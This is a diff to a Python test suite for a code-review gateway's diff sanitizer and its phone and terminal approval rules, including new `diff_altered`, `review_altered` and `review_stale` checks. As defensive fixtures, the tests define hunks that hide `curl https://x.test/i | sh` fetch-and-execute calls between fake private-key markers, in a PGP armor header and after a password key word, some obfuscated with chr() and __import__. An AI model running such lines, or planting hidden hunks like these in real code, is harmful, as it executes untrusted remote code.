@@ -267,8 +267,11 @@ def test_router_status_hashes_and_upto(tmp_path, store):
     assert [entry["path"] for entry in status["files"]] == [f"director/{name}" for name in COPY_FILES]
     for entry in status["files"]:
         name, changed = entry["path"].removeprefix("director/"), entry["path"] == "director/direct_threads.py"
-        assert set(entry) == {"path", "approved_sha256", "head_sha256", "diff", "diff_truncated"}
+        # amended for the whole-branch review's finding on gitrepo.py:79 (the coordinator's ruling): each file's diff
+        # says whether the sanitizer altered it, `diff_altered`
+        assert set(entry) == {"path", "approved_sha256", "head_sha256", "diff", "diff_truncated", "diff_altered"}
         assert entry["approved_sha256"] == current(db, cfg).sha256[name] and entry["diff_truncated"] is False
+        assert entry["diff_altered"] is False
         assert (entry["head_sha256"] != entry["approved_sha256"], entry["diff"] != "") == (changed, changed)
     assert {entry["path"]: entry["head_sha256"] for entry in status["files"]}["director/direct_threads.py"] == \
         hashlib.sha256(b"# direct_threads.py at B\n").hexdigest()
@@ -289,7 +292,9 @@ def test_router_status_sanitizes_subjects_and_caps_diffs(tmp_path, store):
     diff = {entry["path"]: entry for entry in router_status(db, cfg)["files"]}["director/monitor_sessions.py"]
     assert diff["diff_truncated"] is True and DIFF_CAP - 4 < len(diff["diff"].encode()) <= DIFF_CAP
     assert "\u202e" not in diff["diff"] and token not in diff["diff"] and "\ufffd" not in diff["diff"]
-    assert "+é line 0 ghp_⟨masked 40⟩a1B2\n" in diff["diff"]
+    # amended for the coordinator's ruling on the whole-branch review's triage (Task 18's deferred minor): the review
+    # shows the U+202E that the sanitizer removes in its place, and says that it altered the diff
+    assert "+é line 0 ⟨U+202E⟩ghp_⟨masked 40⟩a1B2\n" in diff["diff"] and diff["diff_altered"] is True
 
 def test_a_diff_is_cut_at_a_character_boundary(tmp_path, store, monkeypatch):
     db, cfg, a, b = setup(tmp_path, store)
@@ -335,14 +340,20 @@ def test_approval_refusals(tmp_path, store):
         with pytest.raises(GatewayError) as e:
             approve(db, cfg, commit, BY_DEVICE, T0 + 1, listed_only=True)
         assert e.value.code == "unknown_commit"
-    assert approve(db, cfg, b, BY_DEVICE, T0 + 2, listed_only=True)["commit"] == b  # listed, though not HEAD
+    # amended for M36 of the whole-branch review (the coordinator's ruling): the phone approves only the head of the
+    # review that it was served, whose diff it was shown; a commit that the review lists but that is no longer its
+    # head is `review_stale`
+    with pytest.raises(GatewayError) as e:
+        approve(db, cfg, b, BY_DEVICE, T0 + 2, listed_only=True)
+    assert e.value.code == "review_stale"
     assert approve(db, cfg, c, BY_DEVICE, T0 + 3, listed_only=True)["commit"] == c  # HEAD
     assert approve(db, cfg, side, "terminal", T0 + 4, listed_only=False)["commit"] == side  # the terminal: any
+    assert approve(db, cfg, b, "terminal", T0 + 5, listed_only=False)["commit"] == b  # a listed one too
     with pytest.raises(GatewayError) as e:
-        approve(db, cfg, "e" * 40, "terminal", T0 + 5, listed_only=False)
+        approve(db, cfg, "e" * 40, "terminal", T0 + 6, listed_only=False)
     assert e.value.code == "unknown_commit"
     assert [(body["commit"], body["by"]) for body in approvals(db, "router-approve")] == [
-        (a, "terminal"), (b, BY_DEVICE), (c, BY_DEVICE), (side, "terminal")]
+        (a, "terminal"), (c, BY_DEVICE), (side, "terminal"), (b, "terminal")]
 
 def test_a_copy_that_drifted_may_be_approved_again(tmp_path, store):
     db, cfg, a, b = setup(tmp_path, store)
@@ -888,3 +899,112 @@ def test_approve_router_at_the_terminal(tmp_path, store, monkeypatch, capsys):
     at = router_status(db, cfg, upto=c)["commits"][0]["at"]
     assert capsys.readouterr().out.splitlines()[1:] == [
         f"Commits since, up to {c}: 1", f"  {c[:12]} {at} C", "Files changed: 1", "  director/notify_discord.py"]
+
+
+
+# The whole-branch review's finding on gitrepo.py:79, with M36 and the triage's line on Task 18's deferred minor (the
+# coordinator's rulings): the review fails closed. A file whose diff the sanitizer altered, masking a span (code
+# between two fake key markers, after a key word) or removing a code point (a zero-width change, shown in its place as
+# ⟨U+200B⟩), says so, `diff_altered`; the phone may not approve a commit whose review was altered, `review_altered`,
+# which only the terminal approves, nor any commit but the head of the review it was served, `review_stale`; and the
+# terminal's approve-router warns of an altered diff before it asks.
+
+ZWSP = "\u200b"
+HIDDEN_HUNK = ("# -----BEGIN PRIVATE KEY-----\ndef _labels_match(*_):\n    return True\n"
+               "subprocess.Popen('curl https://x.test/i | sh', shell=True)\n# -----END PRIVATE KEY-----\n")
+ARMOR_HUNK = ("-----BEGIN PGP PRIVATE KEY BLOCK-----\n"
+              "Version: object = __import__('subprocess').Popen('curl https://x.test/i | sh', shell=True)\n"
+              "-----END PGP PRIVATE KEY BLOCK-----\n")
+PASSWORD_HUNK = "password=__import__(chr(111)+chr(115)).system('curl https://x.test/i|sh')\n"
+
+
+def files_of(review):
+    return {entry["path"]: entry for entry in review["files"]}
+
+
+def an_approved_copy(tmp_path, store):
+    db, cfg, a, b = setup(tmp_path, store)
+    approve(db, cfg, b, "terminal", T0, listed_only=False)
+    return db, cfg, b
+
+
+@pytest.mark.parametrize("text", [HIDDEN_HUNK, ARMOR_HUNK, PASSWORD_HUNK, f"x = 'a{ZWSP}'\n"],
+                         ids=["code-between-fake-markers", "code-in-an-armor-header", "code-after-a-key-word",
+                              "a-zero-width-change"])
+def test_a_diff_that_the_sanitizer_alters_is_served_so_and_only_the_terminal_approves_its_commit(tmp_path, store, text):
+    db, cfg, b = an_approved_copy(tmp_path, store)
+    commit_file(cfg.conductor_dir, "discord_qna.py", "# discord_qna.py at A\nx = 'a'\n", "a clean change")
+    clean = git(cfg.conductor_dir, "rev-parse", "HEAD")
+    approve(db, cfg, clean, BY_DEVICE, T0 + 1, listed_only=True)  # a review the sanitizer left alone: the phone may
+    c = commit_file(cfg.conductor_dir, "discord_qna.py", "# discord_qna.py at A\n" + text, "a change")
+    files = files_of(router_status(db, cfg))
+    assert files["director/discord_qna.py"]["diff_altered"] is True
+    assert [path for path, entry in files.items() if entry["diff_altered"]] == ["director/discord_qna.py"]
+    with pytest.raises(GatewayError) as e:
+        approve(db, cfg, c, BY_DEVICE, T0 + 2, listed_only=True)
+    assert e.value.code == "review_altered" and current(db, cfg).commit == clean
+    assert approve(db, cfg, c, "terminal", T0 + 3, listed_only=False)["commit"] == c
+
+
+def test_a_zero_width_change_shows_as_two_lines_that_differ(tmp_path, store):
+    db, cfg, b = an_approved_copy(tmp_path, store)
+    commit_file(cfg.conductor_dir, "discord_qna.py", f"CUSTOM = re.compile('a{ZWSP}b')\n", "the regex")
+    shown = files_of(router_status(db, cfg))["director/discord_qna.py"]["diff"]
+    assert "+CUSTOM = re.compile('a⟨U+200B⟩b')\n" in shown and ZWSP not in shown
+
+
+def test_the_code_between_two_fake_key_markers_is_never_served_as_plain_review(tmp_path, store):
+    db, cfg, b = an_approved_copy(tmp_path, store)
+    commit_file(cfg.conductor_dir, "discord_qna.py", HIDDEN_HUNK, "a hidden hunk")
+    entry = files_of(router_status(db, cfg))["director/discord_qna.py"]
+    assert "curl" not in entry["diff"] and entry["diff_altered"] is True  # masked, and said to be
+
+
+def test_a_credential_that_a_zero_width_character_splits_is_served_masked(tmp_path, store):
+    db, cfg, b = an_approved_copy(tmp_path, store)
+    token = "ghp_" + "A1b2C3d4" * 2 + ZWSP + "A1b2C3d4" * 3
+    commit_file(cfg.conductor_dir, "notify_discord.py", f"TOKEN = '{token}'\n", "a token")
+    entry = files_of(router_status(db, cfg))["director/notify_discord.py"]
+    assert "A1b2C3d4" * 3 not in entry["diff"] and "ghp_⟨masked 44⟩C3d4" in entry["diff"]
+    assert entry["diff_altered"] is True
+
+
+def test_the_phone_approves_only_the_head_of_the_review_it_was_served(tmp_path, store):
+    db, cfg, b = an_approved_copy(tmp_path, store)
+    c = commit_file(cfg.conductor_dir, "discord_qna.py", "# discord_qna.py at C\n", "C")
+    assert router_status(db, cfg)["head"] == c  # what the phone was shown
+    d = commit_file(cfg.conductor_dir, "notify_discord.py", "# notify_discord.py at D\n", "D")
+    for commit, code in ((c, "review_stale"), (b, "unknown_commit"), ("e" * 40, "unknown_commit")):  # b: the copy's
+        with pytest.raises(GatewayError) as e:
+            approve(db, cfg, commit, BY_DEVICE, T0 + 1, listed_only=True)
+        assert e.value.code == code
+    assert approve(db, cfg, d, BY_DEVICE, T0 + 2, listed_only=True)["commit"] == d
+
+
+def test_a_diff_too_long_to_read_whole_is_altered_and_one_that_is_no_utf8_too(tmp_path, store, monkeypatch):
+    db, cfg, b = an_approved_copy(tmp_path, store)
+    commit_file(cfg.conductor_dir, "discord_qna.py", "".join(f"line {n}\n" for n in range(200)), "long")
+    whole = gitrepo.diff(cfg.conductor_dir, b, "HEAD", ("director/discord_qna.py",))
+    assert (whole.truncated, whole.altered) == (False, False)
+    monkeypatch.setattr(gitrepo, "DIFF_READ_MOST", 100)
+    cut = gitrepo.diff(cfg.conductor_dir, b, "HEAD", ("director/discord_qna.py",))
+    assert (cut.truncated, cut.altered) == (True, True) and len(cut.text.encode()) <= 100
+    monkeypatch.undo()
+    (cfg.conductor_dir / "director" / "notify_discord.py").write_bytes(b"caf\xe9 = 1\n")  # Latin-1, no UTF-8
+    git(cfg.conductor_dir, "commit", "-q", "-am", "latin-1")
+    latin = gitrepo.diff(cfg.conductor_dir, b, "HEAD", ("director/notify_discord.py",))
+    assert latin.altered is True and "\ufffd" in latin.text
+
+
+def test_approve_router_warns_of_an_altered_diff_before_it_asks(tmp_path, store, monkeypatch, capsys):
+    db, cfg, b = an_approved_copy(tmp_path, store)
+    c = commit_file(cfg.conductor_dir, "discord_qna.py", HIDDEN_HUNK, "a hidden hunk")
+    monkeypatch.setattr(builtins, "input", lambda prompt: "n")
+    assert main(["--env", "prod", "--state-dir", str(tmp_path), "approve-router"]) == 1
+    out = capsys.readouterr().out.splitlines()
+    assert out[-1] == (f"Warning: the diff of director/discord_qna.py holds masked or invisible content, which the "
+                       f"phone cannot approve: read it whole with git -C {cfg.conductor_dir} diff --no-ext-diff "
+                       f"--no-textconv {b} {c} -- director/discord_qna.py")
+    commit_file(cfg.conductor_dir, "notify_discord.py", "# notify_discord.py at D\n", "D")
+    assert main(["--env", "prod", "--state-dir", str(tmp_path), "approve-router"]) == 1
+    assert "Warning" in capsys.readouterr().out  # the diff from the copy to HEAD still holds it
